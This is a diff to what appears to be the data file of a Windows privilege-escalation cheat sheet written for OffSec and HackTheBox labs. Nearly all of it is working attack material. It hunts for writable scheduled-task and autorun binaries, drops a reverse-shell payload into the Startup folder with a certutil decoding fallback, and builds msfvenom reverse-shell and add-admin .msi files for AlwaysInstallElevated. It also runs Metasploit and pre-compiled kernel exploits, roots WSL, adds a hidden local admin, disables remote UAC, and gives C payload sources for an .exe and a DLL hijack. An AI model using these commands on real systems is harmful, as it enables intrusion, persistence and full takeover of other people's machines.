-        chapter: "9. Escalation path: startup applications",
+        chapter: "8. Escalation path: scheduled tasks, autoruns & startup applications",
         checks: [
             {
-                title: "Add a Malicious Startup Application",
-                description: "Add a startup application that executes automatically when the user logs in.",
-                code: `## add a malicious startup application that executes automatically when the user logs in.
+                title: "Escalation via 'scheduled tasks'",
+                description: "List scheduled tasks and find ones that run as a privileged user and execute a binary/script you can modify.",
+                code: ``,
+                command_list: [
+                    {
+                        "description": "All tasks with details (schtasks)",
+                        "command": `# 1. List all tasks - check Next Run Time, Run As User and Task To Run
+# Note: then check the permissions of each "Task To Run" with icacls
+schtasks /query /fo LIST /v`
+                    },
+                    {
+                        "description": "Tasks that run within the next 10 minutes",
+                        "command": `# 1. Show tasks due in the next 10 min with binary, arguments and run-as user
+$now=Get-Date; $window=$now.AddMinutes(10); $results=Get-ScheduledTask | Where-Object {$_.State -ne 'Disabled'} | ForEach-Object { $info=$_ | Get-ScheduledTaskInfo; if($info.NextRunTime -and $info.NextRunTime -ge $now -and $info.NextRunTime -le $window){ $bin=$_.Actions.Execute; $args=$_.Actions.Arguments; $delta=$info.NextRunTime-$now; "\`n  [!] $($_.TaskName)\`n      Runs In:     $([math]::Floor($delta.TotalMinutes))m $($delta.Seconds)s\`n      Next Run:    $($info.NextRunTime.ToString('yyyy-MM-dd HH:mm:ss'))\`n      Binary:      $(if($bin){$bin}else{'(none)'})\`n      Arguments:   $(if($args){$args}else{'(none)'})\`n      Run As:      $(if($_.Principal.UserId){$_.Principal.UserId}else{'(none)'})\`n      Run Level:   $($_.Principal.RunLevel)\`n      Task Path:   $($_.TaskPath)" }}; if($results){$results}else{Write-Host "No tasks scheduled in the next 10 minutes."}`
+                    },
+                    {
+                        "description": "Full audit of all tasks incl. writable binaries (to file)",
+                        "command": `# 1. Audit all enabled tasks (timing, ACL, signature) to .\\TaskAudit_<date>.txt
+# Note: then search the file for 'WRITABLE!' (a binary you can replace)
+$out=".\\TaskAudit_$(Get-Date -Format 'yyyyMMdd_HHmmss').txt"; $now=Get-Date; $cu=[System.Security.Principal.WindowsIdentity]::GetCurrent(); $cp=New-Object System.Security.Principal.WindowsPrincipal($cu); Get-ScheduledTask | Where-Object {$_.State -ne 'Disabled'} | ForEach-Object { $info=$_ | Get-ScheduledTaskInfo; $bin=$_.Actions.Execute; $fe=$bin -and (Test-Path $bin -ErrorAction SilentlyContinue); $acl=if($fe){Get-Acl $bin}else{$null}; $perms=if($acl){$acl.Access | ForEach-Object {"      - $($_.IdentityReference): $($_.FileSystemRights)"} | Out-String}else{'N/A'}; $sig=if($fe){(Get-AuthenticodeSignature $bin).SignerCertificate.Subject}else{'N/A'}; $hash=if($fe){(Get-FileHash $bin -Algorithm SHA256).Hash}else{'N/A'}; $wr=if($acl){($acl.Access | Where-Object {$_.FileSystemRights -match 'Write|FullControl|Modify' -and ($_.IdentityReference -eq $cu.Name -or $cp.IsInRole($_.IdentityReference))} | Measure-Object).Count -gt 0}else{$false}; $rd=if($info.LastRunTime){$now-$info.LastRunTime}else{$null}; $ds=if($rd){"$([math]::Floor($rd.TotalHours))h $($rd.Minutes)m $($rd.Seconds)s"}else{'N/A'}; $nr=if($info.NextRunTime){$info.NextRunTime-$now}else{$null}; $ns=if($nr -and $nr.TotalSeconds -gt 0){"in $([math]::Floor($nr.TotalDays))d $($nr.Hours)h $($nr.Minutes)m $($nr.Seconds)s"}elseif($nr){"OVERDUE by $([math]::Floor([math]::Abs($nr.TotalHours)))h $([math]::Abs($nr.Minutes))m $([math]::Abs($nr.Seconds))s"}else{'N/A'}; $desc=if($_.Description){if($_.Description.Length -gt 60){$_.Description.Substring(0,60)+'...'}else{$_.Description}}else{'(none)'}; $wt=if($wr){"[WRITABLE!]"}else{""}; $ws=if($wr){"YES - POTENTIAL PRIVESC!"}else{"No"}; "\`n  +==================================================================================+\`n  |  TASK: $($_.TaskName) $wt\`n  +==================================================================================+\`n\`n    [ GENERAL INFO ]\`n      Path:            $($_.TaskPath)\`n      State:           $($_.State)\`n      Author:          $(if($_.Author){$_.Author}else{'(none)'})\`n      Description:     $desc\`n\`n    [ EXECUTION ]\`n      Binary:          $(if($bin){$bin}else{'(none)'})\`n      Arguments:       $(if($_.Actions.Arguments){$_.Actions.Arguments}else{'(none)'})\`n      Working Dir:     $(if($_.Actions.WorkingDirectory){$_.Actions.WorkingDirectory}else{'(none)'})\`n      Run As:          $(if($_.Principal.UserId){$_.Principal.UserId}else{'(none)'})\`n      Run Level:       $($_.Principal.RunLevel)\`n\`n    [ TIMING ]\`n      Current Time:    $($now.ToString('yyyy-MM-dd HH:mm:ss'))\`n      Last Run:        $($info.LastRunTime)\`n      Running For:     $ds\`n      Next Run:        $(if($info.NextRunTime){$info.NextRunTime}else{'(not scheduled)'})\`n      Next Run In:     $ns\`n      Last Result:     $($info.LastTaskResult)\`n      Missed Runs:     $($info.NumberOfMissedRuns)\`n\`n    [ FILE SECURITY ]\`n      Owner:           $(if($acl){$acl.Owner}else{'N/A'})\`n      SHA256:          $hash\`n      Signature:       $(if($sig){$sig}else{'N/A'})\`n      Writable:        $ws\`n      Permissions:\`n$perms\`n  +----------------------------------------------------------------------------------+" } | Out-File -FilePath $out -Encoding UTF8; Write-Host "Saved: $out"`
+                    },
+                ],
+                code_language: bash,
+            },
+            {
+                title: "Escalation via modifiable registry autoruns",
+                description: "Overwrite the executable of a registry autorun.",
+                code: `# 1. Upload PowerUp.ps1, bypass the execution policy and load it
+powershell -ep bypass
+. .\\PowerUp.ps1
 
-# 1. Execute the following command to check the permissions
+# 2. Run all PowerUp checks
+Invoke-AllChecks
+
+# 3. Results under 'Checking for modifiable registry autoruns and configs...'?
+#    Check the file with icacls and replace it; it runs at the next logon`,
+                code_language: powershell,
+            },
+            {
+                title: "Add a Malicious Startup Application",
+                description: "Plant a payload in a writable Startup folder (runs at a user's logon).",
+                code: ``,
+                command_list: [
+                    {
+                        "description": "List all startup applications (Run keys + Startup folders)",
+                        "command": `# 1. List Run/RunOnce entries (HKLM + all users) and Startup folder files
+# Note: check each Command path with icacls - a writable one can be replaced
+if(!(Get-PSDrive HKU -ErrorAction SilentlyContinue)){New-PSDrive -Name HKU -PSProvider Registry -Root HKEY_USERS | Out-Null}; $locs=@("HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run","HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce"); Get-ChildItem HKU:\\ -ErrorAction SilentlyContinue | ForEach-Object { $locs+="HKU:\\$($_.PSChildName)\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run"; $locs+="HKU:\\$($_.PSChildName)\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce" }; $locs | ForEach-Object { $loc=$_; if(Test-Path $loc){ $props=Get-ItemProperty $loc; $props.PSObject.Properties | Where-Object {$_.Name -notmatch '^PS'} | ForEach-Object { [PSCustomObject]@{Name=$_.Name; Command=$_.Value; Location=$loc} }}}; $folders=@("C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup"); Get-ChildItem "C:\\Users" -Directory -ErrorAction SilentlyContinue | ForEach-Object { $folders+="$($_.FullName)\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup" }; $folders | ForEach-Object { Get-ChildItem $_ -Force -ErrorAction SilentlyContinue | Where-Object {$_.Name -ne 'desktop.ini'} | ForEach-Object { [PSCustomObject]@{Name=$_.BaseName; Command=$_.FullName; Location="Startup"} }}`
+                    },
+                    {
+                        "description": "Plant a payload in the all-users Startup folder",
+                        "command": `# 1. Check the permissions of the all-users Startup folder (need F, M or W)
 icacls.exe "C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup"
 
-# 2. if you have Full control or write access, add a malicious file to this location
+# 2a. Copy your payload (e.g. reverse shell) into the Startup folder
 copy "C:\\Path\\to\\malicious.exe" "C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup"
 
-## or when you cannot copy to the 'c:\\ProgramData' folder due to administrative restrictions (copying to the ProgramData folder requires admin privileges in some cases)
+# 2b. If copy is blocked: write it base64-encoded and decode it (certutil)
 certutil -encode shell.exe "C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\shell.hex"
 certutil -decode "C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\shell.hex" "C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\shell.exe"
 
-# 3. wait for an privileged user to login and catch the shell on your listener
-
-###
-# - view all startup applications
-###
-if(!(Get-PSDrive HKU -ErrorAction SilentlyContinue)){New-PSDrive -Name HKU -PSProvider Registry -Root HKEY_USERS | Out-Null}; $locs=@("HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run","HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce"); Get-ChildItem HKU:\\ -ErrorAction SilentlyContinue | ForEach-Object { $locs+="HKU:\\$($_.PSChildName)\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run"; $locs+="HKU:\\$($_.PSChildName)\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce" }; $locs | ForEach-Object { $loc=$_; if(Test-Path $loc){ $props=Get-ItemProperty $loc; $props.PSObject.Properties | Where-Object {$_.Name -notmatch '^PS'} | ForEach-Object { [PSCustomObject]@{Name=$_.Name; Command=$_.Value; Location=$loc} }}}; $folders=@("C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup"); Get-ChildItem "C:\\Users" -Directory -ErrorAction SilentlyContinue | ForEach-Object { $folders+="$($_.FullName)\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup" }; $folders | ForEach-Object { Get-ChildItem $_ -Force -ErrorAction SilentlyContinue | Where-Object {$_.Name -ne 'desktop.ini'} | ForEach-Object { [PSCustomObject]@{Name=$_.BaseName; Command=$_.FullName; Location="Startup"} }}`,
+# 3. Start a listener and wait for a privileged user to log in`
+                    },
+                ],
             },
         ]
     },
     {
-        chapter: "10. Quick search flags, persistence",
+        chapter: "9. Escalation path: AlwaysInstallElevated",
         checks: [
             {
-                title: "search for the file 'local.txt' and 'proof.txt'",
-                description: "",
-                code: `# 1. search for the files 'local.txt' and 'proof.txt' (Offsec)
+                title: "Escalation via 'AlwaysInstallElevated'",
+                description: "AlwaysInstallElevated = 1 (HKLM + HKCU): install a malicious .msi as SYSTEM.",
+                code: ``,
+                command_list: [
+                    {
+                        "description": "Manual: check the registry & install a malicious .msi",
+                        "command": `# Note: run the .msi only once and get the payload right - repeated runs can
+# misbehave (seen on Shenzi, OffSec Proving Grounds)
+
+# 1. Query the Installer policy in HKLM and HKCU
+reg query HKLM\\Software\\Policies\\Microsoft\\Windows\\Installer
+reg query HKCU\\Software\\Policies\\Microsoft\\Windows\\Installer
+
+# 2. Vulnerable only if AlwaysInstallElevated is 0x1 in BOTH keys
+
+# 3a. Generate a reverse shell .msi (attacker machine)
+msfvenom -p windows/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f msi -o rev-{{LPORT}}.msi
+
+# 3b. Or an .msi that adds local admin 'rottenadmin' (attacker machine)
+msfvenom -p windows/adduser USER=rottenadmin PASS=P@ssword123! -f msi -o alwe.msi
+
+# 4a. Upload the .msi and run it directly (verified on Shenzi, OffSec)
+.\\rev-{{LPORT}}.msi # (worked on shenzi - offsec)
+.\\alwe.msi
+
+# 4b. Or install silently (/quiet = no prompts, /qn = no GUI, /i = install)
+msiexec /quiet /qn /i rev-{{LPORT}}.msi
+msiexec /quiet /qn /i alwe.msi`
+                    },
+                    {
+                        "description": "Automated: detect with PowerUp",
+                        "command": `# 1. Run all PowerUp checks (load PowerUp.ps1 first, see chapter 2)
+Invoke-AllChecks
+
+# 2. Results under 'Checking for AlwaysInstallElevated...' mean vulnerable:
+#    create an .msi reverse shell with msfvenom (see the manual entry)`
+                    },
+                ],
+                code_language: powershell,
+            },
+        ]
+    },
+    {
+        chapter: "10. Escalation path: kernel exploits & WSL",
+        checks: [
+            {
+                title: "Metasploit kernel exploitation",
+                description: "Run a suggested local/kernel exploit from a meterpreter session.",
+                code: `# Note: run in msfconsole; requires a meterpreter session on the target
+
+# 1. Background the session (ctrl + z) and list sessions to get its ID
+sessions
+
+# 2. Load the local exploit suggester and set your session ID (replace X)
+use post/multi/recon/local_exploit_suggester
+set SESSION X
+
+# 3. Run it - note the modules marked "The target appears to be vulnerable"
+run
+
+# 4. Select a suggested exploit (example: ms10_015_kitrap0d)
+use exploit/windows/local/ms10_015_kitrap0d
+
+# 5. Set the session to run the exploit through (also check LHOST/LPORT)
+set session X
+
+# 6. Run the exploit - on success you get a new SYSTEM session
+run`,
+                code_language: bash,
+            },
+            {
+                title: "Manual kernel exploitation",
+                description: "Pre-compiled kernel exploits (SecWiki) - last resort, may crash the target.",
+                code: `# 1. List candidate exploits from the systeminfo output (attacker machine)
+./windows-exploit-suggester.py --update
+./windows-exploit-suggester.py --database GENERATED_FILE.xlsx --systeminfo OUTPUT_WINDOWS_SYSTEMINFO.txt
+
+# 2. Get pre-compiled kernel exploits, sorted by MS number (attacker machine)
+git clone https://github.com/SecWiki/windows-kernel-exploits
+
+# 3. Upload the matching exploit (right arch) and run it per its README, e.g.:
+# https://github.com/SecWiki/windows-kernel-exploits/tree/master/MS10-059`,
+                code_language: bash,
+            },
+            {
+                title: "Windows subsystem for Linux",
+                description: "WSL installed? Its filesystem may hold credentials; root in WSL is easy.",
+                code: `# 1. Browse the WSL root filesystem from Windows (path differs per distro package)
+cd C:\\Users\\$($env:USERNAME)\\AppData\\Local\\Packages\\CanonicalGroupLimited.UbuntuonWindows_79rhkp1fndgsc\\LocalState\\rootfs\\
+
+# 2a. Search for bash.exe (run from C:\\ in cmd)
+dir /s bash.exe
+
+# 2b. Search for wsl.exe (run from C:\\ in cmd)
+dir /s wsl.exe
+
+# 3. Check the user, set root as default (distro exe), re-check, spawn a shell
+wsl whoami
+./ubuntun1604.exe config --default-user root
+wsl whoami
+wsl python -c 'BIND_OR_REVERSE_SHELL_PYTHON_CODE'
+`,
+                code_language: bash,
+            },
+        ]
+    },
+    {
+        chapter: "11. Post-exploitation: flags, local admin user & payloads",
+        checks: [
+            {
+                title: "Search for flag files (local.txt, proof.txt, user.txt, root.txt)",
+                description: "Find and print the flag files on the whole C:\\ drive (OffSec: local.txt/proof.txt, HTB: user.txt/root.txt).",
+                code: `# 1. Find and print 'local.txt' and 'proof.txt' (OffSec)
 Get-ChildItem -Path C:\\ -Include "local.txt", "proof.txt" -Recurse -ErrorAction SilentlyContinue | ForEach-Object { "\`n[+] $($_.FullName)"; type $_.FullName }
 
-# 2. search for the files 'user.txt' and 'root.txt' (HTB)
+# 2. Find and print 'user.txt' and 'root.txt' (HTB)
 Get-ChildItem -Path C:\\ -Include "user.txt", "root.txt" -Recurse -ErrorAction SilentlyContinue | ForEach-Object { "\`n[+] $($_.FullName)"; type $_.FullName }
 `,
                 code_language: powershell,
             },
             {
-                title: "create a new local admin user & disable remote UAC",
-                description: "create a new local admin user & disable remote UAC - 1 liner",
-                code: `# 1. create a new local admin user & disable remote UAC - 1 liner
+                title: "Create a new local admin user & disable remote UAC",
+                description: "As admin: add local admin tempUserG and disable remote UAC (psexec/evil-winrm).",
+                code: `# 1. Create user, add it to Administrators, set LocalAccountTokenFilterPolicy = 1
 net user "tempUserG" "DiffPword951" /add
 net localgroup Administrators "tempUserG" /add
 reg add "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System" /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f`,
@@ -1188,8 +1254,8 @@ reg add "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System" /
             },
             {
                 title: "64-bit '.exe' : Create a new local admin user & disable remote UAC",
-                description: "",
-                code: `# COMPILE COMMAND:
+                description: "64-bit .exe that adds local admin tempUserG (for service/task hijacks).",
+                code: `# 1. Save the payload below as payload.c and compile it (attacker machine)
 x86_64-w64-mingw32-gcc payload.c -o payload.exe
 
 ### --- START PAYLOAD --- ###
@@ -1209,9 +1275,9 @@ int main ()
                 code_language: powershell,
             },
             {
-                title: "64-bit '.dll' Create a new local admin user & disable remote UAC",
-                description: "",
-                code: `# COMPILE COMMAND:
+                title: "64-bit '.dll' : Create a new local admin user & disable remote UAC",
+                description: "C source for a 64-bit DLL that creates local admin 'tempUserG' when loaded - use it for DLL hijacking.",
+                code: `# 1. Save the payload below as dll.cpp and compile it (attacker machine)
 x86_64-w64-mingw32-gcc dll.cpp --shared -o output.dll
 
 ### - start DLL payload - ###
@@ -1259,7 +1325,7 @@ LPVOID lpReserved ) // Reserved
 
 ### - end DLL payload - ###`,
                 code_language: powershell,
-            }
+            },
         ]
-    }
+    },
 ]
